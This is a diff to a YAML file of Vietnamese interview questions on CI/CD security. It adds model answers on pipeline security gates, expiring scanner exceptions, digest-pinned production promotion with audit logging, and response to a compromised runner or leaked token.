+          - **Bẫy "ký bằng private key lưu trong CI secret":** Nếu runner hoặc repo bị lộ, attacker có thể đánh cắp private key để ký bất kỳ artifact giả mạo nào; mô hình keyless OIDC (ràng buộc theo workflow/commit) hoặc KMS giới hạn quyền ký theo OIDC trust giúp thu hẹp mạnh bán kính ảnh hưởng.
+          - **Phân biệt Sign vs. Provenance:** Chữ ký đơn thuần chỉ trả lời "ai/hệ thống nào đã ký file này", còn **Provenance Attestation** mới trả lời đầy đủ "được build từ commit nào, workflow nào, lần chạy CI nào" — kết hợp cả hai mới chặn được artifact giả danh từ nhánh chưa duyệt.
         readmeRelated:
           anchorList: []
   - groupID: 4
@@ -68,18 +302,106 @@ interviewQuestion:
       - index: 0
         question: "Bạn thiết kế các cổng bảo mật trong pipeline dựa trên quét mã nguồn, dependency, secrets và artifact như thế nào để xử lý cảnh báo sai, ngoại lệ có thời hạn và yêu cầu chặn phát hành?"
         knowledge: "Tích hợp đa lớp kiểm tra tự động trong pipeline gồm SAST, SCA (dependency/license), secret scanning và quét container/IaC; nguyên tắc phân tầng phản hồi (cảnh báo sớm ở PR so với chặn cứng ở nhánh phát hành theo mức độ nghiêm trọng và khả năng khai thác); quy trình quản trị ngoại lệ minh bạch có người phê duyệt, lý do kỹ thuật và ngày hết hạn tự động."
-        answer: ""
+        answer: |
+          **Trả lời trực diện:**
+          Thiết kế **Security Gate đa tầng** gồm Secret Scanning, SAST, SCA, IaC và Container Scan theo nguyên tắc **phản hồi nhanh nhưng chính xác ở PR, chặn cứng (fail-closed) theo mức độ rủi ro ở nhánh phát hành**, kết hợp quy trình **quản trị ngoại lệ (exception) có lý do, người phê duyệt và ngày hết hạn tự động**.
+
+          **Chiến lược phân tầng cổng bảo mật theo giai đoạn pipeline:**
+
+          | Loại kiểm tra | Ở bước Pull Request (Nhanh, hỗ trợ dev) | Ở bước Release / Deploy Gate (Chặn cứng) |
+          | :--- | :--- | :--- |
+          | **Secret Scanning** | **Chặn ngay (Block)** nếu phát hiện credential thật còn hiệu lực | **Chặn ngay (Block)** trên toàn bộ git diff và image/artifact |
+          | **SAST & IaC Scan** | Quét trên diff, cảnh báo + comment chi tiết để dev sửa sớm | **Chặn** với lỗi High/Critical có độ tin cậy cao |
+          | **SCA (Dependency)** | Cảnh báo gói mới thêm có CVE nghiêm trọng hoặc license cấm | **Chặn** với CVE Critical/High có bản vá hoặc đang bị khai thác (KEV) |
+          | **Container / Artifact Scan** | Chạy tùy chọn hoặc bản dựng nhanh | **Chặn cứng** nếu image chứa secret, malware, hoặc CVE vượt ngưỡng chính sách |
+
+          **Xử lý cảnh báo sai (False Positive) và ngoại lệ có thời hạn:**
+          - **Không để dev tự tắt rule trực tiếp trong code một cách vô điều kiện:** Mọi suppression/waiver phải ghi vào file policy có cấu trúc (ví dụ `.trivyignore` / OPA policy / platform security config) và nằm dưới quyền duyệt của đội AppSec/SecOps qua `CODEOWNERS`.
+          - **Bắt buộc có vòng đời ngoại lệ:** Một bản ghi ngoại lệ hợp lệ chỉ được chấp nhận khi đủ 4 trường: `id_lo_hong`, `ly_do_ky_thuat` (ví dụ: hàm lỗi không reachable trong runtime), `nguoi_phe_duyet` (AppSec/EM), và **`expires_at` (ngày hết hạn, thường 14–30 ngày)**. Quá ngày hết hạn, gate tự động chặn lại để buộc rà soát hoặc vá.
+
+          **Ví dụ minh họa policy ngoại lệ có thời hạn (VEX / Gate policy):**
+          ```yaml
+          exceptions:
+            - cve: CVE-2024-XXXX
+              package: lib-example
+              reason: "Unused module in runtime image; mitigation tracked in SEC-412"
+              approved_by: "secops-lead"
+              expires_at: "2026-12-30"
+          ```
+
+          **Lưu ý & Bẫy phỏng vấn:**
+          - **Bẫy "bật chặn tất cả mọi Critical/Medium ngay từ ngày đầu":** Gây bão false positive và chậm tốc độ giao hàng, khiến lập trình viên tìm cách tắt toàn bộ scanner hoặc lạm dụng cờ bypass. Nên áp dụng chế độ *baseline/ratcheting* (không để tăng thêm lỗi mới) trước khi siết backlog cũ.
+          - **Lỗi thiếu điều kiện fail-closed:** Nếu scanner bị timeout hoặc sập mà bước CI lại dùng `continue-on-error: true` không phân biệt lỗi hạ tầng với pass kiểm tra, attacker có thể cố tình làm scanner quá tải để lọt qua gate.
         readmeRelated:
           anchorList: []
       - index: 1
         question: "Trong quá trình thăng hạng từ staging lên production, bạn kiểm chứng digest hoặc chữ ký của artifact và ghi lại quyền phê duyệt, danh tính triển khai cùng kết quả kiểm tra sau triển khai ra sao?"
         knowledge: "Nguyên tắc build once, deploy many gắn với tham chiếu bất biến (SHA-256 digest) và kiểm tra chữ ký/attestation tại cổng triển khai production để bảo đảm artifact chạy thật trùng khớp bản đã kiểm thử ở staging; tách bạch người viết mã với người phê duyệt triển khai (separation of duties), lưu vết bất biến gồm người duyệt, OIDC identity thực thi và kết quả smoke test/health check sau phát hành."
-        answer: ""
+        answer: |
+          **Trả lời trực diện:**
+          Quá trình thăng hạng từ staging lên production phải tuân thủ nguyên tắc **"Build once, deploy many"**: chỉ triển khai chính xác **SHA-256 digest** đã kiểm thử ở staging (tuyệt đối không rebuild lại), xác minh lại **chữ ký/provenance** tại cổng production, áp dụng **phân tách nhiệm vụ (Separation of Duties)** cho người duyệt và lưu vết kiểm toán bất biến toàn bộ ngữ cảnh phát hành.
+
+          **Quy trình kiểm chứng và ghi nhật ký kiểm toán khi thăng hạng:**
+          1. **Khóa danh tính artifact bằng Digest & xác minh lại chữ ký:**
+             - Staging xuất ra artifact descriptor gắn cố định `image@sha256:...`; bước deploy production nhận đúng digest đó thay vì tag động như `staging-latest`.
+             - Trước khi cấp quyền chạy lên production (tại CD job và Kubernetes Admission Controller như Kyverno/OPA Gatekeeper), hệ thống tự động xác minh chữ ký Cosign, provenance SLSA (build từ nhánh bảo vệ) và trạng thái scan còn hiệu lực (chưa hết TTL).
+          2. **Tách bạch quyền phê duyệt (Separation of Duties):**
+             - Bật cổng phê duyệt thủ công ở `Environment: production` với quy tắc **người duyệt phải khác người tạo PR/commit cuối cùng** (*prevent self-approval*), kèm change ticket / release window nếu thuộc quy định tuân thủ (SOC 2 / PCI-DSS / ISO 27001).
+          3. **Ghi vết kiểm toán bất biến (Immutable Audit Trail):**
+             - Đẩy log có cấu trúc (JSON) sang hệ thống WORM / SIEM ngoài tầm chỉnh sửa của team dev, liên kết đủ 5 thông tin: (a) `artifact_digest` + `git_commit_sha`, (b) `approver_identity` & thời điểm duyệt, (c) `deployer_oidc_subject` (danh tính workflow/role thực thi), (d) `target_environment` & trạng thái verification, và (e) kết quả `smoke_test` / `health_check` sau triển khai (pass/rollback).
+
+          **Ví dụ minh họa bản ghi kiểm toán sau một lần promote lên production:**
+          ```json
+          {
+            "event": "prod_promotion",
+            "artifact": "registry.acme.internal/payments@sha256:9f86d081...",
+            "commit_sha": "7c4a8d09ca3762af61e59520943dc26494f8941b",
+            "approved_by": "release-manager@acme.example",
+            "oidc_actor": "repo:acme/payments:environment:production",
+            "signature_verified": true,
+            "post_deploy_smoke_test": "PASS"
+          }
+          ```
+
+          **Lưu ý & Bẫy phỏng vấn:**
+          - **Bẫy "rebuild khi promote":** Nếu pipeline chạy `docker build` lại một lần nữa trước khi lên production, tuy cùng commit nhưng dependency bên ngoài hoặc timestamp thay đổi có thể cho ra một binary khác hẳn bản đã test ở staging — làm mất ý nghĩa kiểm thử staging.
+          - **Bẫy kiểm tra ở CI nhưng bỏ quên ở Cluster:** Nếu chỉ xác minh chữ ký trong script CD mà không có Admission Policy trên Kubernetes/Runtime, một ai đó có quyền kubectl trực tiếp vẫn có thể đẩy pod dùng image chưa qua kiểm duyệt lên production.
         readmeRelated:
           anchorList: []
       - index: 2
         question: "Nếu phát hiện runner có dấu hiệu bị xâm nhập hoặc token CI bị lộ, bạn sẽ sử dụng nhật ký kiểm toán để khoanh vùng ảnh hưởng, thu hồi quyền và xác minh lại các artifact đã phát hành như thế nào?"
         knowledge: "Quy trình ứng phó sự cố CI/CD theo chuỗi: thu hồi ngay lập tức token/secret/OIDC trust và cô lập runner bị nghi ngờ; truy vết nhật ký kiểm toán (CI audit logs, SCM commit/workflow logs, cloud API logs và registry push logs) theo mốc thời gian để xác định mọi job và artifact chạy trên runner hoặc dùng token đó; tái xây dựng sạch từ nguồn đã xác minh và thay thế các bản phát hành bị ảnh hưởng."
-        answer: ""
+        answer: |
+          **Trả lời trực diện:**
+          Khi nghi ngờ runner bị xâm nhập hoặc token CI bị lộ, phản ứng ưu tiên là **cô lập runner và thu hồi/xoay vòng toàn bộ credential tức thì (Containment)**, sau đó **tương quan 4 nguồn nhật ký kiểm toán** theo mốc thời gian để xác định bán kính ảnh hưởng, rồi **tái xây dựng sạch (clean rebuild) từ mã nguồn đã xác minh** để thay thế mọi artifact đáng ngờ.
+
+          **Quy trình ứng phó sự cố CI/CD theo 4 bước chuẩn:**
+          1. **Ngăn chặn & Cô lập ngay (Containment):**
+             - Ngắt kết nối runner khỏi pool CI và thu giữ snapshot ổ đĩa/bộ nhớ phục vụ điều tra (nếu không phải ephemeral hoặc trước khi tiêu hủy).
+             - Thu hồi token bị lộ, xoay vòng tất cả secrets mà job trên runner đó có thể tiếp cận, và tạm thắt chặt hoặc thu hồi OIDC trust / IAM session đang hoạt động.
+          2. **Khoanh vùng ảnh hưởng bằng tương quan Audit Logs (Scoping):**
+             | Nguồn nhật ký | Câu hỏi điều tra cần trả lời |
+             | :--- | :--- |
+             | **CI Runner & Job Logs** | Từ mốc nghi ngờ xâm nhập (`T0`), những job nào của repo/nhánh nào đã chạy trên runner bị ảnh hưởng? |
+             | **SCM Audit Logs** | Token bị lộ có thực hiện push commit, sửa workflow, tạo tag hoặc đổi branch protection/deploy key không? |
+             | **Artifact Registry Logs** | Digest hoặc tag nào được push/ghi đè từ IP của runner hoặc bằng danh tính CI trong khoảng thời gian sự cố? |
+             | **Cloud API Logs (CloudTrail/Audit)** | Token/OIDC role đó đã gọi API triển khai, đọc secret manager hay tạo IAM credential phụ nào khác? |
+          3. **Xác minh & Tẩy sạch (Eradication & Rebuild Verification):**
+             - Đưa mọi artifact có digest được tạo hoặc chỉnh sửa trong khung thời gian `[T0, T_contain]` vào diện **không tin cậy (tainted)** và chặn/thu hồi khỏi production.
+             - Rà soát toàn bộ commit, PR đã merge và workflow định nghĩa kể từ `T0`; sau đó kích hoạt **tái xây dựng sạch từ commit đã kiểm chứng** trên hạ tầng runner mới hoàn toàn sạch, tạo mới provenance và digest thay thế.
+          4. **Khôi phục & Cải thiện hậu sự cố (Recovery & Lessons Learned):**
+             - Triển khai các bản build sạch mới, giám sát hành vi bất thường trên production (kết nối ra ngoài, tiến trình lạ), và chuyển các persistent runner sang ephemeral + OIDC ngắn hạn để tránh tái diễn.
+
+          **Ví dụ minh họa truy vấn tương quan mốc thời gian sự cố:**
+          ```text
+          [10:12] Runner-07 chạy job bất thường tải payload ngoài -> T0
+          [10:14] CloudTrail ghi nhận STS AssumeRoleWithWebIdentity từ IP Runner-07
+          [10:15] Registry log ghi nhận push image@sha256:bad123... lên repo prod/api
+          => Khoanh vùng: thu hồi IAM session + đánh dấu taint sha256:bad123 + rollback & clean rebuild
+          ```
+
+          **Lưu ý & Bẫy phỏng vấn:**
+          - **Bẫy "chỉ xoay vòng token CI mà quên kiểm tra persistence":** Nếu token hoặc runner đã chạm vào cloud/SCM, kẻ tấn công thường tạo thêm *backdoor IAM user*, *personal access token*, *deploy key* hoặc sửa *webhook/workflow* để giữ quyền truy cập sau khi bạn đổi secret cũ.
+          - **Bẫy xóa sạch runner để "fix nhanh" khi chưa kịp lấy bằng chứng:** Hủy máy chủ ngay lập tức mà không giữ lại logs hệ thống gửi tập trung ra ngoài (SIEM) sẽ làm mất dấu thời điểm `T0`, khiến tổ chức không biết chính xác bản phát hành nào trong quá khứ cần phải build lại.
         readmeRelated:
           anchorList: []
